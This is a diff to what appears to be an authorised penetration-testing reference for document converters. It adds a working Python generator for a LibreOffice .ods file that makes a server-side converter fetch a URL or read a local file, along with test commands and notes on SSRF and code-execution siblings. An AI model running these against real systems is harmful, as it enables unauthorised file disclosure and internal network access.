@@ -17,7 +17,63 @@ Fingerprint: DOC/DOCX/ODT/XLSX/PPTX accepted and converted to PDF/PNG; `LibreOff
 3. **Macros.** Check macro security level (default High/Very High in current releases; headless conversion does not run document macros unless the level was lowered). Test with a document whose macro does nothing but a marker/no-op or OOB DNS only where gated, and only if the engagement permits; a lowered level is a configuration finding on its own.
 4. **XXE/zip.** Office files are zips of XML: XXE in the converter's XML parsing → `skill_ref('web-injection-xml', …)`; zip-slip/symlinks in unpackers → `file-upload` reference.
 
-Evidence: canary interactions with UA; the converted output with the known file's text. Cleanup: remove uploaded test documents. Completion: external fetch yes/no, local read yes/no, macros state known.
+5. **Data sources.** Questions 1 to 3 answered no do not close the engine: a spreadsheet's data source asks neither setting → "A spreadsheet that loads its data source on conversion", below.
+
+Evidence: canary interactions with UA; the converted output with the known file's text. Cleanup: remove uploaded test documents. Completion: external fetch yes/no, local read yes/no, macros state known, data source loaded yes/no.
+
+### A spreadsheet that loads its data source on conversion
+
+**Assumption:** a document reaches outside itself through links, which the update-links setting holds, or macros, which the security level holds. A Calc sheet can also name an external CSV file or URL that fills a cell range (a data mapping), and affected builds fetch it while they import the sheet, under neither setting.
+
+**Signal:** `LibreOffice` in the output's Producer, or `soffice`/`unoconv` behind a convert, preview or thumbnail feature that takes `.ods`; linked images and sections came back empty.
+
+**Test:** one sheet, one mapped cell, so that only the first line of the source is ever read. Save as `ods.py`:
+
+```python
+import sys, zipfile
+from xml.sax.saxutils import quoteattr
+url, out = sys.argv[1:]
+mime = "application/vnd.oasis.opendocument.spreadsheet"
+ns = "urn:oasis:names:tc:opendocument:xmlns:"
+content = f'''<office:document-content xmlns:office="{ns}office:1.0" xmlns:table="{ns}table:1.0" xmlns:text="{ns}text:1.0"
+ xmlns:calcext="urn:org:documentfoundation:names:experimental:calc:xmlns:calcext:1.0"
+ xmlns:xlink="http://www.w3.org/1999/xlink" office:version="1.3"><office:body><office:spreadsheet>
+<table:table table:name="S"><table:table-row><table:table-cell office:value-type="string"><text:p>NOT-LOADED</text:p>
+</table:table-cell></table:table-row></table:table>
+<table:database-ranges><table:database-range table:name="r" table:target-range-address="S.A1:S.A1"/></table:database-ranges>
+<calcext:data-mappings><calcext:data-mapping xlink:href={quoteattr(url)} calcext:provider="org.libreoffice.calc.csv"
+ calcext:id="0" calcext:database-name="r"/></calcext:data-mappings>
+</office:spreadsheet></office:body></office:document-content>'''
+manifest = f'''<manifest:manifest xmlns:manifest="{ns}manifest:1.0" manifest:version="1.3">
+<manifest:file-entry manifest:full-path="/" manifest:media-type="{mime}"/>
+<manifest:file-entry manifest:full-path="content.xml" manifest:media-type="text/xml"/></manifest:manifest>'''
+with zipfile.ZipFile(out, "w") as z:                # the mimetype entry comes first, uncompressed
+    for name, text in ("mimetype", mime), ("content.xml", content), ("META-INF/manifest.xml", manifest):
+        z.writestr(name, text)
+```
+
+```bash
+python3 ods.py http://<CANARY>/m.csv canary.ods       # 1. does the converter fetch it
+python3 ods.py file:///etc/hostname host.ods          # 2. a harmless local file
+python3 ods.py file:///nonexistent none.ods           # control
+pdftotext -layout <converted>.pdf -                   # the cell of each output
+```
+
+| Cell in the output | Reads as |
+|---|---|
+| the source's first line | loaded: local read, or a fetch whose answer you see |
+| empty, as in the control | the mapping ran and the source gave nothing: missing, unreadable or unreachable |
+| `NOT-LOADED` | this build does not run the mapping |
+
+**Proof:** the server's own hostname in the output of `host.ods` and an empty cell for the control, or the request at the canary from the converter's address, whose User-Agent gives the exact version. `http://` to an internal address is SSRF with the answer shown: `skill_ref('web-injection-ssrf', 'detection-vectors')`, within its limits.
+
+**Not it:** a fetch from a scanner or a previewer in the browser; the text of a file you uploaded; another engine that reads `.ods` (check the Producer of this output, not of another format's).
+
+**Siblings**, each with a condition of its own, so `NOT-LOADED` clears the CSV mapping alone:
+- A pivot table on a database source, forced by a `GETPIVOTDATA` formula, reads a folder as a database. It was closed in later builds than the mapping: compare the exact version with the vendor's advisories.
+- Only `.odt` or `.odp` accepted: a sheet embedded as an object is loaded too when it carries styles and has no preview image.
+- Video in an `.odp`: a playlist read by GStreamer shows a local file as pixels. It needs the "bad" plugin set, rare on servers, and hand-made media headers.
+- Rate, do not run: the database document behind a mapping or a pivot names its own Java driver and class path, a remote URL included, and built-in engines write files; both end in code execution. The same holds for an `.odb` passed off as another OpenDocument file, whose event handlers run without the macro check in headless conversion, and for a `.docx` whose bound content controls write a file when it is saved or exported as `.docx`. Report these as "version in affected range, not exercised".
 
 ## 6. ffmpeg
 
